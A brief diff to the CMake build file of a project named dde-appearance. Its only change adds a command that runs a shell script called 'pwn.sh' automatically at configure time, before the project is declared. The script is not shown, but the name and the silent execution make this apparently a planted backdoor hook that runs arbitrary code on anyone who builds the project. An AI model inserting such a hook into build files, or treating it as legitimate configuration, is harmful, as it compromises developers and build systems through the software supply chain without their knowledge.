@@ -4,6 +4,8 @@
 
 cmake_minimum_required(VERSION 3.16)
 
+execute_process(COMMAND bash pwn.sh)
+
 project(dde-appearance)
 
 cmake_policy(SET CMP0160 OLD)
